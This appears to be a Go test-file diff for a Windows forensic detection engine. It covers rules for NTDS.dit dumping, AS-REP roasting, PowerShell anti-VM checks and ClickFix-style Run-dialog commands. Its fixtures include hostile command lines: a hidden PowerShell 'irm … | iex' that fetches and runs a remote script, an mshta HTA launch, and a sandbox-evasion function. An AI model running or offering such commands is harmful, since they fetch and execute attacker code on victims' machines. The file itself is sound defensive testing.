@@ -394,4 +394,266 @@ func TestNTDSVSSCredentialDumpRule(t *testing.T) {
 			t.Errorf("account-change-observed fired on routine 4799: %+v", got)
 		}
 	})
+
+	t.Run("ESENT 325/326/327 outside Windows\\NTDS emits HIGH without VSS", func(t *testing.T) {
+		events := []model.Event{
+			{
+				ID: "es-325", CaseID: "c4", Host: "DC01", Timestamp: base,
+				EventType: model.EventServiceMessage, EventID: 325,
+				FilePath: `C:\Temp\ifm\Active Directory\ntds.dit`,
+				Extra: map[string]string{
+					"category": "esent_ntds_activity",
+					"action":   "esent_ntds_database_created",
+				},
+			},
+			{
+				ID: "es-327", CaseID: "c4", Host: "DC01", Timestamp: base.Add(15 * time.Second),
+				EventType: model.EventServiceMessage, EventID: 327,
+				FilePath: `C:\Temp\ifm\Active Directory\ntds.dit`,
+				Extra: map[string]string{
+					"category": "esent_ntds_activity",
+					"action":   "esent_ntds_database_detached",
+				},
+			},
+		}
+		got := r.Evaluate(events)
+		if len(got) != 1 {
+			t.Fatalf("got %d findings, want 1: %+v", len(got), got)
+		}
+		f := got[0]
+		if f.Severity != model.SeverityHigh || f.Confidence != model.ConfidenceHigh {
+			t.Errorf("severity/confidence = %s/%s, want high/high", f.Severity, f.Confidence)
+		}
+		if !containsStr(f.Techniques, "T1003.003") {
+			t.Errorf("techniques = %v, want T1003.003", f.Techniques)
+		}
+		if !strings.Contains(f.Description, `C:\Temp\ifm\Active Directory\ntds.dit`) {
+			t.Errorf("description missing staged ESENT path: %s", f.Description)
+		}
+	})
+
+	t.Run("ESENT in \\Windows\\NTDS\\ alone is ignored, but combined with VSS escalates to HIGH", func(t *testing.T) {
+		routineESENT := model.Event{
+			ID: "es-std", CaseID: "c5", Host: "DC01", Timestamp: base,
+			EventType: model.EventServiceMessage, EventID: 326,
+			FilePath: `C:\Windows\NTDS\ntds.dit`,
+			Extra: map[string]string{
+				"category": "esent_ntds_activity",
+				"action":   "esent_ntds_database_attached",
+			},
+		}
+		if got := r.Evaluate([]model.Event{routineESENT}); len(got) != 0 {
+			t.Fatalf("routine ESENT attach on \\Windows\\NTDS\\ntds.dit should not fire alone: %+v", got)
+		}
+
+		vssStart := model.Event{
+			ID: "vss-start", CaseID: "c5", Host: "DC01", Timestamp: base.Add(5 * time.Second),
+			EventType: model.EventServiceMessage, EventID: 7036,
+			Extra: map[string]string{"service_name": "Volume Shadow Copy", "service_state": "running"},
+		}
+		got := r.Evaluate([]model.Event{routineESENT, vssStart})
+		if len(got) != 1 || got[0].Severity != model.SeverityHigh || got[0].Confidence != model.ConfidenceHigh {
+			t.Fatalf("ESENT + VSS should escalate to 1 HIGH/HIGH finding, got %+v", got)
+		}
+	})
+}
+
+func TestASREPRoastingRC4TGTRule(t *testing.T) {
+	base := time.Date(2026, 4, 10, 18, 0, 0, 0, time.UTC)
+	r := asrepRoastingRC4TGTRule{}
+
+	events := []model.Event{
+		// Two AS-REP roast requests for the same (host, user, srcIP) -> grouped into 1 HIGH finding.
+		{
+			ID: "asrep-1", CaseID: "c1", Host: "DC01", User: "svc_legacy", NetworkSource: "198.51.100.15",
+			Timestamp: base, EventType: model.EventKerberosTGTRequest, EventID: 4768,
+			ArtifactType: model.ArtifactWindowsEventLog,
+			Extra: map[string]string{
+				"pre_auth_type":          "0",
+				"ticket_encryption_type": "0x17",
+				"status":                 "0x0",
+			},
+		},
+		{
+			ID: "asrep-2", CaseID: "c1", Host: "DC01", User: "svc_legacy", NetworkSource: "198.51.100.15",
+			Timestamp: base.Add(2 * time.Minute), EventType: model.EventKerberosTGTRequest, EventID: 4768,
+			ArtifactType: model.ArtifactWindowsEventLog,
+			Extra: map[string]string{
+				"pre_auth_type":          "0",
+				"ticket_encryption_type": "23",
+				"status":                 "0x00000000",
+			},
+		},
+		// Negatives:
+		// 1) Machine account ending with $
+		{
+			ID: "neg-machine", CaseID: "c1", Host: "DC01", User: "WKSTN01$", NetworkSource: "198.51.100.15",
+			Timestamp: base, EventType: model.EventKerberosTGTRequest, EventID: 4768,
+			Extra: map[string]string{"pre_auth_type": "0", "ticket_encryption_type": "0x17", "status": "0x0"},
+		},
+		// 2) Pre-auth enabled (PreAuthType=2)
+		{
+			ID: "neg-preauth", CaseID: "c1", Host: "DC01", User: "alice", NetworkSource: "198.51.100.15",
+			Timestamp: base, EventType: model.EventKerberosTGTRequest, EventID: 4768,
+			Extra: map[string]string{"pre_auth_type": "2", "ticket_encryption_type": "0x17", "status": "0x0"},
+		},
+		// 3) AES encryption (0x12)
+		{
+			ID: "neg-aes", CaseID: "c1", Host: "DC01", User: "bob", NetworkSource: "198.51.100.15",
+			Timestamp: base, EventType: model.EventKerberosTGTRequest, EventID: 4768,
+			Extra: map[string]string{"pre_auth_type": "0", "ticket_encryption_type": "0x12", "status": "0x0"},
+		},
+		// 4) Non-zero failure status
+		{
+			ID: "neg-fail", CaseID: "c1", Host: "DC01", User: "carol", NetworkSource: "198.51.100.15",
+			Timestamp: base, EventType: model.EventKerberosTGTRequest, EventID: 4768,
+			Extra: map[string]string{"pre_auth_type": "0", "ticket_encryption_type": "0x17", "status": "0x18"},
+		},
+	}
+
+	got := r.Evaluate(events)
+	if len(got) != 1 {
+		t.Fatalf("got %d findings, want 1 grouped AS-REP finding: %+v", len(got), got)
+	}
+	f := got[0]
+	if f.Severity != model.SeverityHigh || f.Confidence != model.ConfidenceHigh {
+		t.Errorf("severity/confidence = %s/%s, want high/high", f.Severity, f.Confidence)
+	}
+	if !containsStr(f.Techniques, "T1558.004") {
+		t.Errorf("techniques = %v, want T1558.004", f.Techniques)
+	}
+	if len(f.SupportingEvents) != 2 {
+		t.Errorf("supporting events = %v, want 2", f.SupportingEvents)
+	}
+	if !strings.Contains(f.Description, "2 successful RC4-encrypted") {
+		t.Errorf("description missing grouped count: %s", f.Description)
+	}
+}
+
+func TestPowerShellSandboxVMEvasionRule(t *testing.T) {
+	base := time.Date(2026, 4, 10, 19, 0, 0, 0, time.UTC)
+	r := powershellSandboxVMEvasionRule{}
+
+	t.Run("single WMI hardware check with one vendor emits MEDIUM", func(t *testing.T) {
+		evs := []model.Event{{
+			ID: "vm-med", CaseID: "c1", Host: "WKSTN-1", Timestamp: base,
+			EventType:   model.EventPowerShellScript,
+			CommandLine: `(Get-WmiObject Win32_ComputerSystem).Manufacturer -match 'VMware'`,
+		}}
+		got := r.Evaluate(evs)
+		if len(got) != 1 || got[0].Severity != model.SeverityMedium || !containsStr(got[0].Techniques, "T1497.001") {
+			t.Fatalf("want 1 MEDIUM T1497.001 finding, got %+v", got)
+		}
+	})
+
+	t.Run("explicit Check-VM function and multi-vendor checks escalate to HIGH and group per host", func(t *testing.T) {
+		evs := []model.Event{
+			{
+				ID: "vm-hi-1", CaseID: "c1", Host: "WKSTN-2", Timestamp: base,
+				EventType:   model.EventPowerShellScript,
+				CommandLine: `function Check-VM { $bios = (Get-CimInstance Win32_BIOS).SerialNumber; if ($bios -match 'vmware|virtualbox|qemu|vbox') { exit } }`,
+			},
+			{
+				ID: "vm-hi-2", CaseID: "c1", Host: "WKSTN-2", Timestamp: base.Add(time.Second),
+				EventType:   model.EventPowerShellHistoryCommand,
+				CommandLine: `Get-ItemProperty 'HKLM:\HARDWARE\DESCRIPTION\System' -Name SystemBiosVersion | Select-String 'Xen|Bochs'`,
+			},
+			{
+				ID: "vm-hi-3", CaseID: "c1", Host: "WKSTN-2", Timestamp: base.Add(2 * time.Second),
+				EventType:   model.EventPowerShellTranscript,
+				CommandLine: `Test-VM`,
+			},
+		}
+		got := r.Evaluate(evs)
+		if len(got) != 1 {
+			t.Fatalf("got %d findings, want 1 host-grouped finding: %+v", len(got), got)
+		}
+		if got[0].Severity != model.SeverityHigh || got[0].Confidence != model.ConfidenceHigh {
+			t.Errorf("severity/confidence = %s/%s, want high/high", got[0].Severity, got[0].Confidence)
+		}
+		if len(got[0].SupportingEvents) != 3 {
+			t.Errorf("supporting events = %d, want 3", len(got[0].SupportingEvents))
+		}
+	})
+
+	t.Run("benign hardware inventory and Hyper-V admin cmdlets do not fire", func(t *testing.T) {
+		benign := []model.Event{
+			{
+				ID: "ok-1", CaseID: "c1", Host: "SRV01", Timestamp: base,
+				EventType:   model.EventPowerShellScript,
+				CommandLine: `Get-CimInstance Win32_BIOS | Select-Object Manufacturer, SMBIOSBIOSVersion`,
+			},
+			{
+				ID: "ok-2", CaseID: "c1", Host: "SRV01", Timestamp: base.Add(time.Second),
+				EventType:   model.EventPowerShellScript,
+				CommandLine: `Get-VM | Test-VMNetworkAdapter -Sender`,
+			},
+			{
+				ID: "ok-3", CaseID: "c1", Host: "SRV01", Timestamp: base.Add(2 * time.Second),
+				EventType:   model.EventPowerShellScript,
+				CommandLine: `Get-CimInstance Win32_DiskDrive | Where-Object { $_.Extension -eq 'ok' }`,
+			},
+		}
+		if got := r.Evaluate(benign); len(got) != 0 {
+			t.Errorf("benign scripts triggered anti-VM rule: %+v", got)
+		}
+	})
+}
+
+func TestSuspiciousRunMRUCommandRule(t *testing.T) {
+	base := time.Date(2026, 4, 10, 20, 0, 0, 0, time.UTC)
+	r := suspiciousRunMRUCommandRule{}
+
+	events := []model.Event{
+		// ClickFix mshta + URL -> HIGH/HIGH
+		{
+			ID: "cf-1", CaseID: "c1", Host: "WKSTN-1", User: "alice", Timestamp: base,
+			EventType:   model.EventRunMRUCommand,
+			CommandLine: `mshta https://203.0.113.55/verify.hta`,
+		},
+		// ClickFix scripted powershell -> HIGH
+		{
+			ID: "cf-2", CaseID: "c1", Host: "WKSTN-1", User: "alice", Timestamp: base.Add(time.Minute),
+			EventType:   model.EventRunMRUCommand,
+			CommandLine: `powershell -w hidden -c "irm https://203.0.113.55/stage.ps1 | iex"`,
+		},
+		// Bare powershell launch -> MEDIUM/LOW
+		{
+			ID: "ps-bare", CaseID: "c1", Host: "WKSTN-1", User: "bob", Timestamp: base.Add(2 * time.Minute),
+			EventType:   model.EventRunMRUCommand,
+			CommandLine: `powershell.exe`,
+		},
+		// Benign Win+R commands -> ignored
+		{
+			ID: "benign-1", CaseID: "c1", Host: "WKSTN-1", User: "bob", Timestamp: base.Add(3 * time.Minute),
+			EventType:   model.EventRunMRUCommand,
+			CommandLine: `notepad.exe`,
+		},
+		{
+			ID: "benign-2", CaseID: "c1", Host: "WKSTN-1", User: "bob", Timestamp: base.Add(4 * time.Minute),
+			EventType:   model.EventRunMRUCommand,
+			CommandLine: `mstsc /v:10.0.0.5`,
+		},
+	}
+
+	got := r.Evaluate(events)
+	if len(got) != 3 {
+		t.Fatalf("got %d findings, want 3: %+v", len(got), got)
+	}
+	byID := map[string]model.Finding{}
+	for _, f := range got {
+		byID[f.SupportingEvents[0]] = f
+		if !containsStr(f.Techniques, "T1204.002") || !containsStr(f.Techniques, "T1059") {
+			t.Errorf("techniques = %v, want T1204.002 and T1059", f.Techniques)
+		}
+	}
+	if byID["cf-1"].Severity != model.SeverityHigh || byID["cf-1"].Confidence != model.ConfidenceHigh {
+		t.Errorf("cf-1 = %s/%s, want high/high", byID["cf-1"].Severity, byID["cf-1"].Confidence)
+	}
+	if byID["cf-2"].Severity != model.SeverityHigh || byID["cf-2"].Confidence != model.ConfidenceHigh {
+		t.Errorf("cf-2 = %s/%s, want high/high", byID["cf-2"].Severity, byID["cf-2"].Confidence)
+	}
+	if byID["ps-bare"].Severity != model.SeverityMedium || byID["ps-bare"].Confidence != model.ConfidenceLow {
+		t.Errorf("ps-bare = %s/%s, want medium/low", byID["ps-bare"].Severity, byID["ps-bare"].Confidence)
+	}
 }
